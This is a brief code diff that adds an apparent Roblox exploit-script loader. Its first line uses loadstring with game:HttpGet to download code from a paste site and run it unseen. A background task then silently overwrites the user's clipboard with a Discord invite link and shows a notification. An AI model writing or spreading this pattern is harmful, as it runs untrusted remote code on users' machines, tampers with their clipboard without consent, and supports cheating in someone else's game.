@@ -1,0 +1,11 @@
+loadstring(game:HttpGet("https://paste.debian.net/plainh/2d25e4a2/", true))()-- Auto copy Discord link after 5 seconds
+task.spawn(function()
+    task.wait(5)
+    setclipboard("https://discord.gg/zFAQkBkZ")
+    WindUI:Notify({
+        Title = "Discord Copied!",
+        Content = "Join our community! Link copied to clipboard.",
+        Icon = "message-circle",
+        Duration = 4
+    })
+end)
